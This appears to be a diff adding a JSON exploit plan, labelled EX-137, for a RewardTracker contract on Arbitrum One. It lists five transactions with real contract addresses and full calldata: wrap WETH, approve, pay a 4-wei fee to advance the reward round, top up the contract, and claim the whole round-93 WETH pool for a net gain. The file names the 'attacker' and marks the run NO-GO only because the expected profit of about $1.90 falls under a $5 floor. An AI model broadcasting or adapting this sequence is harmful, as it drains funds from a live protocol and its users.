@@ -1,0 +1,63 @@
+{
+  "ex_id": "EX-137",
+  "chain": "Arbitrum One",
+  "chain_id": 42161,
+  "verdict": "NO-GO (economic: expected net ~$1.90 < $5 floor)",
+  "note": "Unsigned call sequence for audit/reproduction only; broadcast script uses forge script from env key. Never submit to public RPC without understanding ordering risk.",
+  "required_state_at_pin": {
+    "pinned_block": 536385081,
+    "live_check_block": 536392870,
+    "currentInfoIndex": 93,
+    "lastCalculateTime": 1791129908,
+    "calculateInterval": 259200,
+    "weth_pool_wei": 223778787554896446,
+    "rt_weth_balance_wei": 1278579369099529,
+    "topup_wei": 222500208185796913,
+    "min_fee_wei": 4
+  },
+  "transactions": [
+    {
+      "step": 1,
+      "to": "0x82aF49447D8a07e3bd95BD0d56f35241523fBab1",
+      "function": "deposit()",
+      "value_wei": 222500208185796917,
+      "calldata": "0xd0e30db0",
+      "note": "Wrap topup + 4 wei fee in WETH; attacker must hold ETH for this value plus gas"
+    },
+    {
+      "step": 2,
+      "to": "0x82aF49447D8a07e3bd95BD0d56f35241523fBab1",
+      "function": "approve(address,uint256)",
+      "calldata_selector": "0x095ea7b3",
+      "args": [
+        "0x8d6Fd7e2806D6FEb1B18394705b7CC28DcdB51f0",
+        "max"
+      ],
+      "note": "Approve RewardTracker for WETH fee"
+    },
+    {
+      "step": 3,
+      "to": "0x8d6Fd7e2806D6FEb1B18394705b7CC28DcdB51f0",
+      "function": "payTradingFee(address,uint256)",
+      "calldata": "0x223512fb00000000000000000000000082af49447d8a07e3bd95bd0d56f35241523fbab10000000000000000000000000000000000000000000000000000000000000004",
+      "note": "Credits 1 wei reward in round 93 and advance currentInfoIndex to 94"
+    },
+    {
+      "step": 4,
+      "to": "0x82aF49447D8a07e3bd95BD0d56f35241523fBab1",
+      "function": "transfer(address,uint256)",
+      "calldata": "0xa9059cbb0000000000000000000000008d6fd7e2806d6feb1b18394705b7cc28dcdb51f000000000000000000000000000000000000000000000000003167ac2af5d6931",
+      "note": "Top up RewardTracker by 222,500,208,185,796,913 wei WETH so the round-93 pool transfer succeeds"
+    },
+    {
+      "step": 5,
+      "to": "0x8d6Fd7e2806D6FEb1B18394705b7CC28DcdB51f0",
+      "function": "claimReward()",
+      "calldata": "0xb88a802f",
+      "note": "Receives full round-93 WETH pool 223,778,787,554,896,446 wei; net +1,278,579,369,099,529 wei WETH"
+    }
+  ],
+  "expected_gross_profit_wei_weth": 1278579369099529,
+  "expected_exit_quote_usdc_units_100": 1970907,
+  "expected_net_all_in_usd": 1.9
+}
